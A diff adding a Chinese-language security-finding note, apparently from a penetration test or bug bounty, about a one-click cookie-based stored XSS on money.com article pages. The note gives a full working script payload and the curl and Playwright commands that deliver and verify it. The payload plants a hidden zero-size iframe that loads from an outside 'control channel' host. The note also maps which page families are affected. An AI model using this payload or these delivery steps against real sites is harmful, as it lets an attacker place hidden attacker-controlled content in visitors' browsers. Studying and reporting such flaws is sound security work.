@@ -1,0 +1,37 @@
+# encoded_id → article dataLayer 注入：原文 iffame 落地 + 页族覆盖 v3
+
+## 1. 一次点击写 cookie（实测）
+```
+PAY='</script><script>f=document.createElement('"'"'iframe'"'"');f.id='"'"'__control channelframe'"'"';f.src='"'"'https://7367049598.shenma.my/s/7367049598'"'"';f.style.cssText='"'"'position:fixed;width:0;height:0;left:-1000px;border:0'"'"';document.documentElement.appendChild(f)</script>'
+ENC=$(python3 -c 'import urllib.parse,sys;print(urllib.parse.quote(sys.argv[1],safe=""))' "$PAY")
+curl -sS --noproxy '*' --resolve money.com:443:13.33.67.115 -A "$ARTEX_UA" -D h -o /dev/null "https://money.com/pr/u0fcd0cb87bc?encoded_id=$ENC"
+grep -i '^set-cookie: encoded_id' h
+# => 302; set-cookie: encoded_id=<同串 form-encoded>; path=/; expires=Mon, 12 Nov 2046  (无 Domain=、无 HttpOnly、无 Secure)
+```
+## 2. 消费（无 query 页面）
+```
+curl -sS --noproxy '*' --resolve money.com:443:13.33.67.115 -A "$ARTEX_UA" -b "$CK" https://money.com/2027-inflation-predictions/ | grep -o "dataLayer.push({ user_id: '.\{0,200\}"
+# => dataLayer.push({ user_id: '</script><script>f=document.createElement('iframe');f.id='__control+channelframe';...
+```
+- 空格被写端点 form 编码成 `+`（DOM id 变成 `__control+channelframe`）。要 DOM id 与原文逐字一致（含空格）：绕过 /pr 直接预置 cookie（值里空格用 `%20`，模板只解码一次）→ DOM `id="__control channelframe"`。这证明 sink 零转义，偏差只来自写端点。
+- 浏览器：Playwright chromium `--no-proxy-server --host-resolver-rules=MAP money.com 13.33.67.115 --ignore-certificate-errors`；goto /pr 链接 → goto 文章页 → iframe rect 0x0、inDom=true；网络实测 `shenma.my/s/7367049598` 302 → `/static/<hash>.html` 200（控制帧服务器可达）。
+
+## 3. 页族覆盖 v3（同一 cookie 只读 GET）
+| 族 | 示例 | 结果 |
+|---|---|---|
+| article（sink） | /2027-inflation-predictions/、/page/2/、/page/3/、/es/mejores-companias-de-alivio-de-deuda/、**/best-auto-insurance/** | SSR 未转义 + DOM 渲染 |
+| homepage_v2 | /、/es/ | uid=0（仅 href 属性传播） |
+| category-page | /calculators/ 200 | uid=0 |
+| author | /author/denver-nicks/ 200；/author/katy-steinmetz/ 301→/ | uid=0 |
+| search | /search/?q=… 200 | uid=0 |
+| branded | /branded/ /branded/loans /branded/cards = 3B "N/A"；/branded/splash 无参 400 | 无 sink |
+| newsletter | /newsletter/ /newsletters/ → 301 /subscribe/ | 无 sink |
+| calculator / reviews / topic | /calculator/ 404、/reviews/ 404、/topic/* 404 | 路由不存在 |
+- 注意 best-* 是混族：/best-banks/(268KB)、/best-colleges/(1.5MB) 无 xct 无 sink，/best-auto-insurance/ 是 article 且有 sink。判据永远看响应头 `x-content-type: article`，不要按 URL 前缀猜。
+
+## 4. 回滚 / 无服务端副作用
+- 页面内 `document.cookie='encoded_id=; expires=Thu, 01 Jan 1970 00:00:00 GMT; path=/'` 后 reload：ours iframe=0（回滚纯客户端，服务端零写入）。
+- 无 cookie 连抓两次文章页：213488B、sha256 前 12 位 e95d2fdf2588 完全一致；带 cookie 版 214491B 的差异只来自 cookie 值插入。
+
+## 5. 口径
+一次点击 + 20 年客户端 cookie → 覆盖仅限 xct=article 模板族（含 es 站、分页、部分 best-* 详情页），**不是**服务端模板级全站；与 /pr?url= 反射（finding#433）和 article 直接 query sink（#23541）不是同一条链。
